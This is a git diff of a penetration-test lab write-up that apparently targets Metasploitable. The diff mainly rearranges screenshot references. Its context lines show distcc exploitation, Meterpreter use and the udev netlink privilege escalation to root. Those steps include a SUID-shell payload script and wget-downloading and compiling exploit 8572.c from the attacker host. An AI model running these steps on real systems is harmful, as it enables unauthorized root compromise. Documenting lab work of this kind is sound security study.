@@ -199,9 +199,7 @@ id
 uid=1(daemon) gid=1(daemon) groups=1(daemon)
 ```
 
-`sudo -l` for the `daemon` account required a password that is not known — unlike `msfadmin`, this is a system account with no usable credential:
-
-![sudo -l password prompt for daemon](images/14-distcc-sudo-l-password-prompt.png)
+`sudo -l` for the `daemon` account required a password that is not known — unlike `msfadmin`, this is a system account with no usable credential (see the `sudo -l` prompt in the screenshot above).
 
 ### Upgrading to Meterpreter for local enumeration
 
@@ -217,6 +215,8 @@ msf exploit(distcc_exec) > sessions -u 1
 [*] Meterpreter session 2 opened (192.168.242.128:4433 -> 192.168.242.132:35059)
 ```
 
+![Meterpreter session confirmed — getuid and sysinfo](images/16-local-exploit-suggester-results.png)
+
 ### Local exploit suggestion
 
 ```
@@ -224,8 +224,6 @@ msf > use post/multi/recon/local_exploit_suggester
 msf post(multi/recon/local_exploit_suggester) > set SESSION 2
 msf post(multi/recon/local_exploit_suggester) > run
 ```
-
-![local_exploit_suggester results](images/16-local-exploit-suggester-results.png)
 
 Several viable local privilege escalation paths were identified, including:
 
@@ -250,9 +248,6 @@ msf exploit(linux/local/udev_netlink) > set SESSION 2
 msf exploit(linux/local/udev_netlink) > run
 ```
 
-![First run before the netlink PID is set](images/18-udev-module-first-attempt.png)
-![Module options: NetlinkPID and SESSION](images/19-udev-module-options.png)
-
 ```
 [*] Attempting to autodetect netlink pid...
 [*] Meterpreter session, using get_processes to find netlink pid
@@ -261,8 +256,6 @@ msf exploit(linux/local/udev_netlink) > run
 [-] Exploit failed: NoMethodError undefined method `length' for nil
 [*] Exploit completed, but no session was created.
 ```
-
-![Module autodetects the PID but fails with a Ruby error](images/20-udev-module-autodetect-fail.png)
 
 Manually setting the PID produced the exact same internal error:
 
@@ -329,7 +322,6 @@ echo 'chmod +xs /tmp/rootbash' >> /tmp/run
 chmod +x /tmp/run
 ```
 
-![Session list and the payload script being written](images/25-sessions-list-use-fail.png)
 ![Writing the /tmp/run payload script](images/26-payload-script-written.png)
 
 ```
@@ -341,8 +333,6 @@ ls -la /tmp/run
 -rwxr-xr-x 1 daemon daemon 61 Dec 31 13:04 /tmp/run
 ```
 
-![Confirming the payload script content and permissions](images/27-cat-tmp-run-script.png)
-
 **Transferring and compiling the exploit on the target**, using an HTTP server hosted on the attacker box:
 
 ```
@@ -352,9 +342,6 @@ wget http://192.168.242.128:8000/8572.c
 200 OK
 13:10:18 (852.00 MB/s) - `8572.c' saved [2757/2757]
 ```
-
-![wget pulling 8572.c on the target](images/28-wget-8572-c-target.png)
-![Full session output, gcc/wget checks through download](images/29-wget-full-session.png)
 
 ```
 gcc 8572.c -o 8572
@@ -369,9 +356,6 @@ gcc 8572.c -o 8572
 ps aux | grep udevd
 root   2793  0.0  0.1  2092  636 ?  S<s  12:10  0:00 /sbin/udevd --daemon
 ```
-
-![ps aux showing udevd running as root, PID 2793](images/31-rootbash-payload-script.png)
-![Wider view confirming the udevd PID](images/32-ps-aux-udevd-pid.png)
 
 So the correct argument is **2792** (2793 − 1). An initial run against the daemon's own PID (2793) produced no payload; running against 2792 succeeded:
 
@@ -395,8 +379,6 @@ root
 id
 uid=1(daemon) gid=1(daemon) euid=0(root) egid=0(root) groups=1(daemon)
 ```
-
-![whoami root, id showing euid=0(root)](images/35-root-whoami-id-final.png)
 
 Effective UID/GID are `0 (root)` — full root access achieved via distcc → udev netlink, even though the real UID stays `daemon` (expected for a SUID shell invoked with `-p`, which preserves privileges rather than dropping them).
 
